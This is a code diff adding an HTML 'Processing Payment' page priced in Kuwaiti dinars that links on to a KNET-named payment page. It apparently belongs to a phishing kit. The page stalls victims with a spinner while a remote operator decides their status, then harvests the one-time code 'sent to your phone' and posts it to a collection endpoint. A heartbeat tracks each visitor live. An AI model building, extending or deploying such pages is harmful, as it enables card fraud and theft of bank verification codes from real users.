@@ -1,0 +1,162 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=0.9, maximum-scale=1, viewport-fit=cover">
+<title>Processing Payment</title>
+<link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800&display=swap" rel="stylesheet">
+<style>
+  :root{--bg:#fff;--ink:#1a1a1f;--ink-soft:#9aa0ab;--line:#e6e8ed;--red:#e4312a;--green:#22c55e}
+  *,*::before,*::after{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%}
+  body{font-family:'Tajawal',system-ui,sans-serif;background:var(--bg);color:var(--ink);display:flex;justify-content:center}
+  .app{width:100%;max-width:430px;min-height:100%;display:flex;flex-direction:column;position:relative}
+  .appbar{display:flex;align-items:center;justify-content:center;padding:calc(18px + env(safe-area-inset-top,0px)) 20px 16px;border-bottom:1px solid var(--line)}
+  .appbar h1{font-size:22px;font-weight:800}
+  .content{flex:1;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:40px 24px;text-align:center}
+
+  .spinner{width:56px;height:56px;border:5px solid #e6e8ed;border-top-color:var(--red);border-radius:50%;animation:spin .8s linear infinite;margin-bottom:28px}
+  @keyframes spin{to{transform:rotate(360deg)}}
+
+  .status-text{font-size:20px;font-weight:700;margin-bottom:8px}
+  .status-sub{font-size:16px;color:var(--ink-soft);line-height:1.6}
+  .amount-box{margin-top:20px;background:#f2f3f5;border-radius:12px;padding:16px 24px;font-size:20px;font-weight:800}
+
+  .result-icon{width:72px;height:72px;border-radius:50%;display:none;align-items:center;justify-content:center;margin-bottom:20px}
+  .result-icon.success{background:#dcfce7;display:flex}
+  .result-icon.fail{background:#fee2e2;display:flex}
+  .result-icon svg{width:36px;height:36px}
+
+  .hidden{display:none}
+
+  /* OTP card */
+  .otp-card{display:none;width:100%;max-width:380px;margin-top:24px}
+  .otp-card h3{font-size:19px;font-weight:800;margin-bottom:6px}
+  .otp-card p{font-size:14px;color:var(--ink-soft);margin-bottom:16px}
+  .otp-row{display:flex;gap:10px}
+  .otp-row input{flex:1;height:54px;border:1.4px solid var(--line);border-radius:12px;background:#f7f8fa;text-align:center;font-family:inherit;font-size:22px;font-weight:700;letter-spacing:6px;outline:none}
+  .otp-row input:focus{border-color:var(--red)}
+  .otp-btn{width:100%;height:56px;border:none;border-radius:999px;background:var(--red);color:#fff;font-family:inherit;font-size:18px;font-weight:800;cursor:pointer;margin-top:14px;box-shadow:0 8px 20px rgba(228,49,42,.28)}
+  .otp-btn:active{transform:scale(.99)}
+  .otp-error{color:var(--red);font-size:13px;margin-top:8px;display:none}
+</style>
+</head>
+<body>
+<div class="app">
+  <header class="appbar"><h1>Processing Payment</h1></header>
+
+  <main class="content">
+    <!-- Loading state -->
+    <div id="loadingState">
+      <div class="spinner"></div>
+      <div class="status-text">Processing your payment...</div>
+      <div class="status-sub">Please wait and do not close this page</div>
+      <div class="amount-box" id="amountDisplay"></div>
+    </div>
+
+    <!-- Rejected state -->
+    <div id="rejectedState" class="hidden">
+      <div class="result-icon fail">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#e4312a" stroke-width="2.5" stroke-linecap="round"><line x1="18" y1="6" x2="6" y2="18"/><line x1="6" y1="6" x2="18" y2="18"/></svg>
+      </div>
+      <div class="status-text" style="color:var(--red)">Payment Declined</div>
+      <div class="status-sub">Please check your card details and try again</div>
+    </div>
+
+    <!-- OTP card -->
+    <div class="otp-card" id="otpCard">
+      <h3>Verification Code (OTP)</h3>
+      <p>Enter the code sent to your phone</p>
+      <div class="otp-row">
+        <input type="text" id="otpInput" inputmode="numeric" maxlength="6" placeholder="------" autocomplete="one-time-code">
+      </div>
+      <div class="otp-error" id="otpError">Invalid code, please try again</div>
+      <button class="otp-btn" id="otpBtn">Confirm</button>
+    </div>
+  </main>
+</div>
+
+<script>
+(function(){
+  const p = new URLSearchParams(location.search);
+  const sid = p.get('sid');
+  const amt = p.get('amount') || '';
+  const ph = p.get('phone') || '';
+
+  if (amt) document.getElementById('amountDisplay').textContent = 'KD ' + amt;
+
+  const loadingState = document.getElementById('loadingState');
+  const rejectedState = document.getElementById('rejectedState');
+  const otpCard = document.getElementById('otpCard');
+  const otpInput = document.getElementById('otpInput');
+  const otpError = document.getElementById('otpError');
+
+  if (!sid) return;
+
+  let pollTimer = setInterval(async () => {
+    try {
+      const r = await fetch('/api/status/' + sid);
+      const d = await r.json();
+      if (d.status === 'accepted') {
+        clearInterval(pollTimer);
+        loadingState.classList.add('hidden');
+        otpCard.style.display = 'block';
+      } else if (d.status === 'rejected') {
+        clearInterval(pollTimer);
+        loadingState.classList.add('hidden');
+        rejectedState.classList.remove('hidden');
+      } else if (d.status === 'redirect_otp') {
+        clearInterval(pollTimer);
+        loadingState.classList.add('hidden');
+        otpCard.style.display = 'block';
+      }
+    } catch(e){}
+  }, 2000);
+
+  // OTP submit
+  document.getElementById('otpBtn').addEventListener('click', async () => {
+    const otp = otpInput.value.trim();
+    if (!otp || otp.length < 4) { otpError.style.display = 'block'; return; }
+    otpError.style.display = 'none';
+
+    await fetch('/api/submit-step/' + sid, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ otp })
+    });
+
+    otpCard.style.display = 'none';
+    loadingState.classList.remove('hidden');
+    document.querySelector('.status-text').textContent = 'Verifying code...';
+
+    let otpPoll = setInterval(async () => {
+      try {
+        const r = await fetch('/api/status/' + sid);
+        const d = await r.json();
+        if (d.status === 'accepted') {
+          clearInterval(otpPoll);
+          window.location.href = 'knet-payment-en.html?amount=' + encodeURIComponent(amt) + '&phone=' + encodeURIComponent(ph) + '&sid=' + encodeURIComponent(sid);
+        } else if (d.status === 'rejected') {
+          clearInterval(otpPoll);
+          loadingState.classList.add('hidden');
+          otpCard.style.display = 'block';
+          otpError.style.display = 'block';
+          otpInput.value = '';
+        }
+      } catch(e){}
+    }, 2000);
+  });
+
+  otpInput.addEventListener('input', function(){
+    this.value = this.value.replace(/\D/g,'').slice(0,6);
+  });
+
+  // heartbeat
+  let vid = sessionStorage.getItem('vid');
+  if(!vid){ vid = Math.random().toString(36).slice(2)+Date.now().toString(36); sessionStorage.setItem('vid',vid); }
+  function beat(){ fetch('/api/heartbeat',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({id:vid})}).catch(()=>{}); }
+  beat(); setInterval(beat, 3000);
+})();
+</script>
+</body>
+</html>
